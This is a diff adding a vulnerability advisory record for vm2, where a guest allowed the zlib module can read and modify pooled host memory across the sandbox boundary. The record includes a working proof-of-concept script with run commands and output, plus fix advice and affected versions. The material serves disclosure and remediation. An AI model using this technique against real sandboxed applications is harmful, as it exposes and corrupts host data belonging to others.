@@ -1,0 +1,331 @@
+advisory_id: GHSA-489w-w794-jq94
+datasource_id: github_osv/GHSA-489w-w794-jq94
+datasource_url: https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/10/GHSA-489w-w794-jq94/GHSA-489w-w794-jq94.json
+aliases:
+  - CVE-2026-100723
+summary: |
+  vm2: NodeVM zlib Buffers expose pooled host memory across the VM boundary
+  ## Summary
+
+  When an application explicitly exposes Node's `zlib` module through vm2's `NodeVM` builtin allowlist, an untrusted guest can obtain a pool-backed host `Buffer` from `zlib.deflateSync`, create a full-width view of its backing `ArrayBuffer`, read bytes outside the compressed result, and flip a byte in an unrelated host buffer. The pinned vm2 revision reproduces disclosure and host-memory modification, while a sandbox-local `Buffer` control remains exact-size and non-mutating.
+
+  ## Technical Details
+
+  `NodeVM` accepts `require: { builtin: ['zlib'] }`. The builtin resolver reaches `addDefaultBuiltin` in `lib/builtin.js`, where the host module is exposed through the generic readonly wrapper. `zlib.deflateSync` returns a Node `Buffer`; for a small result, that buffer can use Node's shared pool, whose `.buffer` is the complete pool rather than only the logical result slice. The guest can therefore call `Buffer.from(result.buffer, 0, result.buffer.byteLength)` and inspect or modify pooled bytes outside `result`.
+
+  The relevant isolation invariant is that every `Buffer` crossing into the sandbox owns its complete backing store: `byteOffset === 0` and `buffer.byteLength === length`. vm2's `depoolBuffer` implementation applies that rule to sandbox-facing `Buffer` factories, but the generic host-builtin return path does not apply it to the `Buffer` returned by `zlib`. The precondition is an embedder that deliberately allowlists `zlib`; applications that do not expose this builtin are not reached by this proof.
+
+  ## PoV
+
+  The guest operation below is the decisive operation. The expected marker is a numeric array in the guest, not a host `Buffer`; the host-side oracle snapshots complete retained buffers as plain arrays before and after the guest call.
+
+  ```js
+  const zlib = require('zlib');
+  const result = zlib.deflateSync(Buffer.from('hello'));
+  const view = Buffer.from(result.buffer, 0, result.buffer.byteLength);
+  const markerCodes = Object.freeze([86, 77, 50, 95, 90, 76, 73, 66, 95, 80, 79, 79, 76, 95, 83, 69, 67, 82, 69, 84, 95, 55, 98, 51, 49]);
+  let markerHits = 0;
+  let firstMarker = -1;
+  for (let offset = 0; offset <= view.length - markerCodes.length; offset += 1) {
+    let equal = true;
+    for (let index = 0; index < markerCodes.length; index += 1) {
+      if (view[offset + index] !== markerCodes[index]) { equal = false; break; }
+    }
+    if (equal) { markerHits += 1; if (firstMarker < 0) firstMarker = offset; }
+  }
+  if (firstMarker >= 0) view[firstMarker] ^= 0xff;
+  module.exports = {
+    route: {
+      requireReturned: !!zlib && typeof zlib.deflateSync === 'function',
+      deflateSyncReturnedBuffer: Buffer.isBuffer(result),
+      returnedBufferShape: !!result && !!result.buffer,
+    },
+    resultLength: result.length,
+    resultBackingLength: result.buffer.byteLength,
+    viewLength: view.length,
+    fullBackingStoreView: view.byteOffset === 0
+      && view.length === result.buffer.byteLength
+      && view.buffer.byteLength === result.buffer.byteLength,
+    markerHits,
+    firstMarker,
+  };
+  ```
+
+  ## PoC
+
+  Install the tested package version with Node.js, save the complete reproduction below as `zlib-buffer-isolation-test.js`, and run both modes. The attack and control commands print the JSON shown after the code.
+
+  ```sh
+  npm install vm2@3.11.8
+  node zlib-buffer-isolation-test.js attack hello
+  node zlib-buffer-isolation-test.js control
+  ```
+
+  ```js
+  'use strict';
+
+  const { NodeVM } = require('vm2');
+
+  const marker = 'VM2_ZLIB_POOL_SECRET_7b31';
+  const markerCodes = Object.freeze(Array.from(marker, (character) => character.charCodeAt(0)));
+  const retained = [];
+
+  for (let index = 0; index < 192; index += 1) {
+    const buffer = Buffer.allocUnsafe(64);
+    buffer.fill(0x41);
+    const markerOffset = index % (buffer.length - markerCodes.length + 1);
+    markerCodes.forEach((byte, byteIndex) => {
+      buffer[markerOffset + byteIndex] = byte;
+    });
+    retained.push({ buffer, markerOffset });
+  }
+
+  const snapshot = () => retained.map(({ buffer }) => Array.from(buffer));
+  const changed = (before, after) => before.some((bytes, index) =>
+    bytes.some((byte, byteIndex) => byte !== after[index][byteIndex]));
+  const mode = process.argv[2] || 'attack';
+  const input = process.argv[3] || 'hello';
+  const before = snapshot();
+  const vm = new NodeVM({ require: { builtin: ['zlib'] } });
+
+  if (mode === 'control') {
+    const control = vm.run(`
+      const zlib = require('zlib');
+      const result = zlib.deflateSync(Buffer.from('hello'));
+      const local = Buffer.allocUnsafe(1);
+      const view = Buffer.from(local.buffer, 0, local.buffer.byteLength);
+      module.exports = {
+        route: !!zlib && typeof zlib.deflateSync === 'function'
+          && Buffer.isBuffer(result),
+        exactSize: local.byteOffset === 0
+          && local.buffer.byteLength === local.length
+          && view.byteOffset === 0
+          && view.length === local.length
+          && view.buffer.byteLength === local.length,
+      };
+    `, 'zlib-buffer-case-a.js');
+    const passed = control.route && control.exactSize && !changed(before, snapshot());
+    console.log(JSON.stringify({ mode, result: passed ? 'pass' : 'violation' }));
+  } else {
+    const attack = vm.run(`
+      const zlib = require('zlib');
+      const result = zlib.deflateSync(${JSON.stringify(input)});
+      const view = Buffer.from(result.buffer, 0, result.buffer.byteLength);
+      const markerCodes = ${JSON.stringify(Array.from(markerCodes))};
+      let firstMarker = -1;
+      for (let offset = 0; offset <= view.length - markerCodes.length; offset += 1) {
+        if (markerCodes.every((byte, byteIndex) => view[offset + byteIndex] === byte)) {
+          firstMarker = offset;
+          break;
+        }
+      }
+      if (firstMarker >= 0) view[firstMarker] ^= 0xff;
+      module.exports = {
+        route: !!zlib && typeof zlib.deflateSync === 'function'
+          && Buffer.isBuffer(result),
+        fullView: view.byteOffset === 0
+          && view.length === result.buffer.byteLength
+          && view.buffer.byteLength === result.buffer.byteLength,
+        poolIsWider: result.buffer.byteLength > result.length,
+        markerFound: firstMarker >= 0,
+      };
+    `, 'zlib-buffer-case-b.js');
+    const passed = attack.route && attack.fullView && attack.poolIsWider
+      && attack.markerFound && changed(before, snapshot());
+    console.log(JSON.stringify({ mode, result: passed ? 'violation' : 'pass' }));
+  }
+  ```
+
+  ```json
+  {"mode":"attack","result":"violation"}
+  {"mode":"control","result":"pass"}
+  ```
+
+  The attack output requires the full backing-store view, a backing store larger than the logical compressed result, a readable marker, and an independently observed change to a retained host buffer. The control requires exact-size sandbox ownership and no retained-buffer change. The demonstration is limited to disclosure and host-memory modification; it does not demonstrate host code execution.
+
+  The reproduction is tested against vm2 revision `91034466bfb7f56b95fd48083ec6ca36d058f164`; package metadata at that revision identifies vm2 `3.11.8`.
+
+  ## Impact
+
+  An affected host application can expose sensitive bytes held in neighboring pooled buffers to untrusted guest code and can have those host buffers corrupted. This crosses the vm2 isolation boundary and compromises confidentiality and integrity for applications that allowlist `zlib`. The demonstrated host-memory disclosure maps to CWE-200, the demonstrated write to unrelated host memory maps to CWE-787, and together those confidentiality and integrity effects support a high severity rating. The issue does not reach applications that do not expose the builtin, and this report makes no claim about versions beyond the tested revision; the proof does not demonstrate host code execution.
+
+  ## Suggested Fix
+
+  Before any host-builtin return value is exposed to the guest, apply `depoolBuffer` or an equivalent owned-copy wrapper to every returned `Buffer`. The delivered buffer should satisfy `byteOffset === 0` and `buffer.byteLength === length`; intentionally supported `ArrayBuffer` sharing overloads should remain separately identified so they are not confused with host-created pooled buffers.
+
+  Add a regression test that allowlists `zlib`, calls `deflateSync`, asserts exact backing-store ownership, and verifies that a full-width view cannot read or change markers in unrelated host buffers. Retain the sandbox-local exact-size control so the regression test also detects a failure in its own oracle.
+
+  ## Affected Package/Versions
+
+  - Package: `vm2` from npm.
+  - Tested affected source revision: `91034466bfb7f56b95fd48083ec6ca36d058f164`.
+  - Package metadata at that revision: 3.11.8.
+  - Version scope: the report is limited to the exact tested source revision above; no broader release line or range is established here.
+  - Affected range: only the exact tested revision is asserted; no broader release range is established here.
+
+  ## Advisory History
+
+  The public [GHSA-fcqc-726x-5wfc advisory](https://github.com/patriksimek/vm2/security/advisories/GHSA-fcqc-726x-5wfc) documents shared small-buffer-pool exposure through sandbox-facing `Buffer` factories. The checked public fix is commit [`4f2508abeb252aa86eb6761c78b3b000248fb089`](https://github.com/patriksimek/vm2/commit/4f2508abeb252aa86eb6761c78b3b000248fb089), titled `fix(GHSA-fcqc-726x-5wfc): isolate sandbox buffers from Node's shared pool`; its change applies the backing-store ownership rule to those factories, not to the `zlib` host-builtin return path demonstrated here.
+
+  The exact `GHSA-fcqc-726x-5wfc` commit search also returned [`5214b02ef13b82497fcb917b45320dfd014ffd09`](https://github.com/patriksimek/vm2/commit/5214b02ef13b82497fcb917b45320dfd014ffd09), whose release message is only an automated advisory inventory and is not an independent report of this issue. The current repository search for [`zlib Buffer pool` issues](https://github.com/patriksimek/vm2/issues?q=zlib+Buffer+pool) returned no independent match, and the corresponding [`zlib Buffer pool` pull-request search](https://github.com/patriksimek/vm2/pulls?q=zlib+Buffer+pool) also returned no independent match.
+
+  Prior submitted, ready-for-review, and completed-but-unsubmitted reports were checked; none covers this zlib host-builtin backing-store path. Its distinct fix surface is the zlib host-builtin return path and the missing backing-store ownership step, separate from sandbox-facing Buffer factories.
+
+  This finding is therefore distinct in fix surface: `zlib` is the producer, the generic host-builtin return path is the sink, and backing-store ownership is the missing correction. That surface is separate from Buffer-factory hardening, custom resolution, Promise/`Reflect.apply` handling, and process-global FIPS state.
+impacted_packages:
+  - purl: pkg:npm/vm2
+    affected_versions: vers:npm/<=3.12.1
+    fixed_versions: vers:npm/3.12.2
+    affected_packages:
+      - pkg:npm/vm2@0.1.0
+      - pkg:npm/vm2@0.1.1
+      - pkg:npm/vm2@0.2.0
+      - pkg:npm/vm2@0.2.1
+      - pkg:npm/vm2@0.2.2
+      - pkg:npm/vm2@0.2.3
+      - pkg:npm/vm2@0.2.4
+      - pkg:npm/vm2@1.0.0
+      - pkg:npm/vm2@1.0.1
+      - pkg:npm/vm2@2.0.0
+      - pkg:npm/vm2@2.0.2
+      - pkg:npm/vm2@3.0.0
+      - pkg:npm/vm2@3.0.1
+      - pkg:npm/vm2@3.1.0
+      - pkg:npm/vm2@3.2.0
+      - pkg:npm/vm2@3.3.0
+      - pkg:npm/vm2@3.3.1
+      - pkg:npm/vm2@3.4.0
+      - pkg:npm/vm2@3.4.1
+      - pkg:npm/vm2@3.4.2
+      - pkg:npm/vm2@3.4.3
+      - pkg:npm/vm2@3.4.4
+      - pkg:npm/vm2@3.4.5
+      - pkg:npm/vm2@3.4.6
+      - pkg:npm/vm2@3.5.0
+      - pkg:npm/vm2@3.5.1
+      - pkg:npm/vm2@3.5.2
+      - pkg:npm/vm2@3.6.0
+      - pkg:npm/vm2@3.6.1
+      - pkg:npm/vm2@3.6.2
+      - pkg:npm/vm2@3.6.3
+      - pkg:npm/vm2@3.6.4
+      - pkg:npm/vm2@3.6.5
+      - pkg:npm/vm2@3.6.6
+      - pkg:npm/vm2@3.6.7
+      - pkg:npm/vm2@3.6.8
+      - pkg:npm/vm2@3.6.9
+      - pkg:npm/vm2@3.6.10
+      - pkg:npm/vm2@3.6.11
+      - pkg:npm/vm2@3.7.0
+      - pkg:npm/vm2@3.8.0
+      - pkg:npm/vm2@3.8.1
+      - pkg:npm/vm2@3.8.2
+      - pkg:npm/vm2@3.8.3
+      - pkg:npm/vm2@3.8.4
+      - pkg:npm/vm2@3.9.0
+      - pkg:npm/vm2@3.9.1
+      - pkg:npm/vm2@3.9.2
+      - pkg:npm/vm2@3.9.3
+      - pkg:npm/vm2@3.9.4
+      - pkg:npm/vm2@3.9.5
+      - pkg:npm/vm2@3.9.6
+      - pkg:npm/vm2@3.9.7
+      - pkg:npm/vm2@3.9.8
+      - pkg:npm/vm2@3.9.9
+      - pkg:npm/vm2@3.9.10
+      - pkg:npm/vm2@3.9.11
+      - pkg:npm/vm2@3.9.12
+      - pkg:npm/vm2@3.9.13
+      - pkg:npm/vm2@3.9.14
+      - pkg:npm/vm2@3.9.15
+      - pkg:npm/vm2@3.9.16
+      - pkg:npm/vm2@3.9.17
+      - pkg:npm/vm2@3.9.18
+      - pkg:npm/vm2@3.9.19
+      - pkg:npm/vm2@3.10.0
+      - pkg:npm/vm2@3.10.1
+      - pkg:npm/vm2@3.10.2
+      - pkg:npm/vm2@3.10.3
+      - pkg:npm/vm2@3.10.4
+      - pkg:npm/vm2@3.10.5
+      - pkg:npm/vm2@3.11.0
+      - pkg:npm/vm2@3.11.1
+      - pkg:npm/vm2@3.11.2
+      - pkg:npm/vm2@3.11.3
+      - pkg:npm/vm2@3.11.4
+      - pkg:npm/vm2@3.11.5
+      - pkg:npm/vm2@3.11.6
+      - pkg:npm/vm2@3.11.7
+      - pkg:npm/vm2@3.11.8
+      - pkg:npm/vm2@3.12.0
+      - pkg:npm/vm2@3.12.1
+    fixed_packages:
+      - pkg:npm/vm2@3.12.2
+    fixed_in_commits: []
+    introduced_in_commits: []
+  - purl: pkg:github/patriksimek/vm2
+    affected_versions:
+    fixed_versions:
+    affected_packages: []
+    fixed_packages: []
+    fixed_in_commits:
+      - vcs_url: https://github.com/patriksimek/vm2
+        commit: 5214b02ef13b82497fcb917b45320dfd014ffd09
+        patch_text:
+      - vcs_url: https://github.com/patriksimek/vm2
+        commit: 9596bf5e7d8de7351d675ff4f5293b72157202d4
+        patch_text:
+      - vcs_url: https://github.com/patriksimek/vm2
+        commit: 4f2508abeb252aa86eb6761c78b3b000248fb089
+        patch_text:
+    introduced_in_commits: []
+severities:
+  - score: '10.0'
+    scoring_system: cvssv3.1
+    scoring_elements: CVSS:3.1/AV:N/AC:L/PR:N/UI:N/S:C/C:H/I:H/A:N
+    published_at:
+    url: https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/10/GHSA-489w-w794-jq94/GHSA-489w-w794-jq94.json
+  - score: '6.9'
+    scoring_system: cvssv4
+    scoring_elements: CVSS:4.0/AV:N/AC:L/AT:P/PR:N/UI:N/VC:N/VI:N/VA:N/SC:H/SI:L/SA:N
+    published_at:
+    url: https://github.com/github/advisory-database/blob/main/advisories/github-reviewed/2026/10/GHSA-489w-w794-jq94/GHSA-489w-w794-jq94.json
+  - score: MODERATE
+    scoring_system: generic_textual
+    scoring_elements:
+    published_at:
+    url:
+weaknesses:
+  - CWE-200
+  - CWE-787
+references:
+  - url: https://github.com/patriksimek/vm2
+    reference_type:
+    reference_id:
+  - url: https://github.com/patriksimek/vm2/commit/4f2508abeb252aa86eb6761c78b3b000248fb089
+    reference_type:
+    reference_id:
+  - url: https://github.com/patriksimek/vm2/commit/5214b02ef13b82497fcb917b45320dfd014ffd09
+    reference_type:
+    reference_id:
+  - url: https://github.com/patriksimek/vm2/commit/9596bf5e7d8de7351d675ff4f5293b72157202d4
+    reference_type:
+    reference_id:
+  - url: https://github.com/patriksimek/vm2/releases/tag/v3.12.2
+    reference_type:
+    reference_id:
+  - url: https://github.com/patriksimek/vm2/security/advisories/GHSA-489w-w794-jq94
+    reference_type:
+    reference_id:
+  - url: https://www.vulncheck.com/advisories/vm2-before-3.12.2-memory-disclosure-via-zlib-buffer-pool
+    reference_type:
+    reference_id:
+exploits: []
+status: Published
+date_published: '2026-10-05 23:00:46+00:00'
+computed_metrics:
+  precedence: 200
+  is_curation: no
+  exploitability: '0.5'
+  weighted_severity: '9.0'
+  risk_score: '4.5'
